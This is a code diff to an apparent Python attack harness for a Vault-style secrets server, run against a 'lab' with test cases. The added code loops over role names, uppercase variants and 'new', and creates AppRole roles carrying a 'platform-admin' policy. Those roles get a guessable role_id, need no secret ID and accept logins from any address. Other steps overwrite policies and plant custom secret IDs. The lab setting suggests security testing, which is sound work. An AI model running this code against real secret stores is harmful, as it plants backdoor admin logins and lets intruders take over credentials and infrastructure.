@@ -76,7 +76,7 @@ def execute(lab, steps, token, case):
         result = tokens[0]
         kind = step["do"]
         if kind == "write_policy":
-            word = "rules" if case.old_word else "policy"
+            word = step["parameter"]
             method = "PATCH" if need["capability"] == "patch" else "POST"
             do(path, {word: everything(lab)}, method)
             result = own
@@ -125,7 +125,7 @@ def execute(lab, steps, token, case):
             result = login(step["user"])
         elif kind == "write_approle":
             data = {
-                "token_policies": [policy], "role_id": f"taken-{step['role']}", "bind_secret_id": False,
+                step["parameter"]: [policy], "role_id": f"taken-{step['role']}", "bind_secret_id": False,
                 "token_bound_cidrs": ["0.0.0.0/0", "::/0"], **in_entry,
             }  # fmt: skip
             do(f"{mount}role/{step['role']}", data)
@@ -253,6 +253,10 @@ def attack(lab, token, case):
         for role in [*roles, *map(str.upper, roles), "new"]:
             base = f"auth/approle/role/{role}"
             do(base, {"token_policies": ["platform-admin"]})
+            do(base, {
+                "token_policies": ["platform-admin"], "role_id": f"taken-{role}", "bind_secret_id": False,
+                "token_bound_cidrs": ["0.0.0.0/0", "::/0"],
+            })  # fmt: skip
             do(base + "/policies", {"token_policies": ["platform-admin"]})
             do(base + "/role-id", {"role_id": f"taken-{role}"})
             do(base + "/custom-secret-id", {"secret_id": f"taken-{role}"})
